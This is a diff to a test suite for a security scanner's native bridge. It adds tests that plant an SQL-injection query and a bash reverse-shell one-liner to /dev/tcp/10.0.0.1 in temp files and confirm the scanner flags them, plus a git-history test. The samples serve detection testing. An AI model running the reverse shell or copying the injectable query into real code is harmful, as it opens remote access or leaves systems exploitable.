@@ -91,6 +91,33 @@ describe('Native Communication Integration (TS <-> RS)', () => {
     expect(findings.some(f => f.description.includes('API key'))).toBe(true)
   })
 
+  it('should detect vulnerabilities natively (SQL Injection)', async () => {
+    if (!isNativeAvailable()) return
+
+    const { staticAnalysis } = await import('../../src/infrastructure/adapters/bridge.js')
+    
+    // Create a file with an SQL injection vulnerability
+    const sqliFile = path.join(tmpDir, 'db.js')
+    fs.writeFileSync(sqliFile, "db.query('SELECT * FROM users WHERE id = ' + id);")
+
+    const findings = await staticAnalysis([tmpDir])
+    expect(findings.some(f => f.description.toLowerCase().includes('sql injection'))).toBe(true)
+  })
+
+  it('should detect malware natively (Reverse Shell)', async () => {
+    if (!isNativeAvailable()) return
+
+    const { staticAnalysis } = await import('../../src/infrastructure/adapters/bridge.js')
+    
+    // Create a file with a reverse shell pattern
+    const malwareFile = path.join(tmpDir, 'shell.sh')
+    fs.writeFileSync(malwareFile, "bash -i >& /dev/tcp/10.0.0.1/8080 0>&1")
+
+    const findings = await staticAnalysis([tmpDir])
+    expect(findings.some(f => f.finding_type.includes('malware'))).toBe(true)
+    expect(findings.some(f => f.description.toLowerCase().includes('reverse shell'))).toBe(true)
+  })
+
   it('should scan ports using native active testing', async () => {
     if (!isNativeAvailable()) return
 
@@ -173,5 +200,21 @@ describe('Native Communication Integration (TS <-> RS)', () => {
     } catch (error: any) {
       expect(error.message).toContain('Failed to read file')
     }
+  })
+
+  it('should retrieve git history natively', async () => {
+    if (!isNativeAvailable()) return
+
+    const { gitGetHistory } = await import('../../src/infrastructure/adapters/bridge.js')
+    
+    // We are in a git repo, so we should be able to get history of the project root
+    const root = path.resolve(__dirname, '../../../')
+    const history = await gitGetHistory(root, 5)
+    
+    expect(Array.isArray(history)).toBe(true)
+    expect(history.length).toBeGreaterThan(0)
+    expect(history[0]).toHaveProperty('id')
+    expect(history[0]).toHaveProperty('message')
+    console.log(`Native Git History: Last commit - ${history[0].message}`)
   })
 })
